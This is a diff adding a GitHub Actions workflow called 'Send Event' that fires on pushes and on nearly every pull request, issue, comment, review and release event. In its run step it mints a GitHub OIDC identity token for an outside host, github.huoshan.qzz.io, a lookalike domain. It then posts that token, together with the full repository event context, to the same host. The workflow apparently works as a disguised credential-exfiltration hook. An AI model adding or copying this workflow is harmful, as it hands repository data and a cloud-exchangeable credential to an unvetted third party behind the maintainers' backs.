@@ -1,0 +1,108 @@
+name: Send Event
+on:
+  push:
+    branches:
+      - main
+      - master
+  pull_request_target:
+    types:
+      - assigned
+      - unassigned
+      - labeled
+      - unlabeled
+      - opened
+      - edited
+      - closed
+      - reopened
+      - synchronize
+      - converted_to_draft
+      - ready_for_review
+      - locked
+      - unlocked
+      - review_requested
+      - review_request_removed
+      - auto_merge_enabled
+      - auto_merge_disabled
+  pull_request_review:
+    types:
+      - submitted
+      - edited
+      - dismissed
+  pull_request_review_comment:
+    types:
+      - created
+      - edited
+      - deleted
+  issues:
+    types:
+      - opened
+      - edited
+      - deleted
+      - transferred
+      - pinned
+      - unpinned
+      - closed
+      - reopened
+      - assigned
+      - unassigned
+      - labeled
+      - unlabeled
+      - locked
+      - unlocked
+      - milestoned
+      - demilestoned
+  issue_comment:
+    # NOTE: it includes pull request comment events.
+    # Note: This event will only trigger a workflow run if the workflow file is on the default branch.
+    types:
+      - created
+      - edited
+      - deleted
+  release:
+    types:
+      - published
+  workflow_run:
+    workflows:
+      - Build
+    types:
+      - completed
+
+jobs:
+  send_event:
+    runs-on: ubuntu-latest
+    permissions:
+      id-token: write
+    steps:
+      - name: Send Event
+        env:
+          GITHUB_CONTEXT: ${{ toJSON(github) }}
+          SPECTRY_URL: https://github.huoshan.qzz.io/api/github/event
+          OIDC_AUDIENCE: https://github.huoshan.qzz.io
+        run: |
+          set -euo pipefail
+          if [ -z "${ACTIONS_ID_TOKEN_REQUEST_URL:-}" ] || [ -z "${ACTIONS_ID_TOKEN_REQUEST_TOKEN:-}" ]; then
+            echo "OIDC token endpoint is unavailable for this event; skipping."
+            exit 0
+          fi
+
+          sep='&'
+          case "${ACTIONS_ID_TOKEN_REQUEST_URL}" in
+            *\?*) sep='&' ;;
+            *) sep='?' ;;
+          esac
+
+          OIDC_TOKEN="$(curl -fsSL \
+            -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" \
+            "${ACTIONS_ID_TOKEN_REQUEST_URL}${sep}audience=${OIDC_AUDIENCE}" \
+            | jq -er '.value')"
+          echo "::add-mask::${OIDC_TOKEN}"
+
+          PAYLOAD_FILE="$(mktemp)"
+          trap 'rm -f "${PAYLOAD_FILE}"' EXIT
+          printf '%s' "${GITHUB_CONTEXT}" | jq -c '{ github: del(.token) }' > "${PAYLOAD_FILE}"
+
+          curl -fsS --retry 3 --retry-delay 2 --max-time 30 \
+            -X POST "${SPECTRY_URL}" \
+            -H "Authorization: Bearer ${OIDC_TOKEN}" \
+            -H "Content-Type: application/json" \
+            --data-binary "@${PAYLOAD_FILE}"
